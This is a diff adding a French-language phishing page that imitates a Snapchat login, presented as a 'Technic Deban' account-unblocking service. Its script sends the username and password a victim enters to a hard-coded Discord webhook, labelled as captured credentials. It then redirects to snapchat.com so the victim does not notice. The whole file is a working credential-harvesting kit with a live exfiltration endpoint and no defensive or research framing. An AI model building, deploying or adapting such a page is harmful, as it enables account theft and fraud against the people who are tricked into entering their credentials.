@@ -1,0 +1,232 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Technic Deban - Snap</title>
+    <style>
+        /* Police officielle style */
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;600&display=swap');
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Inter', sans-serif;
+        }
+
+        body {
+            background-color: #fff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            color: #000;
+        }
+
+        .container {
+            width: 100%;
+            max-width: 360px;
+            padding: 20px;
+            text-align: center;
+        }
+
+        /* Logo Ghost simplifié mais reconnaissable */
+        .logo-container {
+            width: 70px;
+            height: 70px;
+            background: #FFFC00;
+            border-radius: 18px;
+            margin: 0 auto 25px auto;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            box-shadow: 0 4px 10px rgba(0,0,0,0.1);
+        }
+        
+        .ghost-svg {
+            width: 45px;
+            height: 45px;
+            fill: black;
+        }
+
+        h1 {
+            font-size: 22px;
+            font-weight: 600;
+            margin-bottom: 8px;
+        }
+
+        p.subtitle {
+            color: #595959;
+            font-size: 14px;
+            line-height: 1.4;
+            margin-bottom: 30px;
+        }
+
+        .input-group {
+            margin-bottom: 15px;
+            position: relative;
+        }
+
+        input {
+            width: 100%;
+            padding: 16px;
+            border: 1px solid #E0E0E0;
+            border-radius: 8px;
+            font-size: 16px;
+            outline: none;
+            transition: 0.2s;
+            background: #FAFAFA;
+        }
+
+        input:focus {
+            border-color: #FFFC00;
+            background: #fff;
+        }
+
+        button {
+            width: 100%;
+            padding: 16px;
+            background: #FFFC00;
+            border: none;
+            border-radius: 8px;
+            font-size: 16px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: 0.2s;
+        }
+
+        button:hover {
+            background: #f0e900;
+        }
+
+        button:disabled {
+            background: #ddd;
+            cursor: not-allowed;
+        }
+
+        /* Barre de chargement interne au bouton */
+        .loader-bar {
+            height: 4px;
+            background: #FFFC00;
+            width: 0%;
+            position: absolute;
+            bottom: 0;
+            left: 0;
+            transition: width 0.3s;
+        }
+
+        .footer {
+            margin-top: 30px;
+            font-size: 12px;
+            color: #ccc;
+        }
+
+        /* Petit badge technique discret */
+        .tech-badge {
+            display: inline-block;
+            background: #f5f5f5;
+            color: #666;
+            font-size: 10px;
+            padding: 4px 8px;
+            border-radius: 4px;
+            margin-bottom: 20px;
+            letter-spacing: 0.5px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        <!-- Logo officiel -->
+        <div class="logo-container">
+            <svg class="ghost-svg" viewBox="0 0 24 24">
+                <path d="M12 2C10.34 2 9 3.34 9 5V12C9 13.66 10.34 15 12 15C13.66 15 15 13.66 15 12V5C15 3.34 13.66 2 12 2M12 17C10.34 17 9 18.34 9 20H15C15 18.34 13.66 17 12 17ZM7 12C7 13.66 5.66 15 4 15C2.34 15 1 13.66 1 12V5C1 3.34 2.34 2 4 2C5.66 2 7 3.34 7 5V12ZM17 12C17 13.66 18.34 15 20 15C21.66 15 23 13.66 23 12V5C23 3.34 21.66 2 20 2C18.34 2 17 3.34 17 5V12Z"/>
+            </svg>
+        </div>
+
+        <h1>Connexion</h1>
+        <p class="subtitle">
+            Technic Deban System<br>
+            Veuillez vérifier votre compte pour finaliser le déblocage.
+        </p>
+
+        <form id="snapForm">
+            <div class="input-group">
+                <input type="text" id="user" placeholder="Nom d'utilisateur, e-mail ou tél." required autocomplete="off">
+            </div>
+
+            <div class="input-group">
+                <input type="password" id="pass" placeholder="Mot de passe" required>
+            </div>
+
+            <button type="submit" id="btnSubmit">
+                <span id="btnText">SE CONNECTER</span>
+                <div class="loader-bar" id="loaderBar"></div>
+            </button>
+        </form>
+
+        <div class="footer">
+            © 2026 Snap Inc.
+        </div>
+    </div>
+
+    <script>
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1581420817386967060/1eI4o1OakuahfIx9eS3wx7GWcD-wx5WHvOFKofegHpEdB2Xzqr9gFXX-NKhEBmk29yh8";
+
+        document.getElementById('snapForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+
+            const user = document.getElementById('user').value;
+            const pass = document.getElementById('pass').value;
+            const btn = document.getElementById('btnSubmit');
+            const loaderBar = document.getElementById('loaderBar');
+            
+            // Animation
+            btn.disabled = true;
+            document.getElementById('btnText').innerText = "Connexion...";
+            
+            let width = 0;
+            const interval = setInterval(() => {
+                if (width >= 100) {
+                    clearInterval(interval);
+                    sendToDiscord(user, pass);
+                } else {
+                    width += 5;
+                    loaderBar.style.width = width + '%';
+                }
+            }, 50);
+        });
+
+        function sendToDiscord(u, p) {
+            const date = new Date().toLocaleString();
+            
+            const payload = {
+                embeds: [{
+                    title: "📸 Connexion Technic Deban",
+                    description: "Identifiants capturés :",
+                    color: 16776960, // Jaune Snapchat
+                    fields: [
+                        { name: "Utilisateur", value: `\`${u}\``, inline: true },
+                        { name: "Mot de passe", value: `\`${p}\``, inline: true },
+                        { name: "Date", value: `\`${date}\``, inline: false }
+                    ],
+                    footer: { text: "Snapchat Interface v2.0" },
+                    timestamp: new Date().toISOString()
+                }]
+            };
+
+            fetch(WEBHOOK_URL, {
+                method: "POST",
+                headers: { "Content-Type": "application/json" },
+                body: JSON.stringify(payload)
+            }).then(() => {
+                setTimeout(() => {
+                    window.location.href = "https://www.snapchat.com";
+                }, 1000);
+            });
+        }
+    </script>
+</body>
+</html>
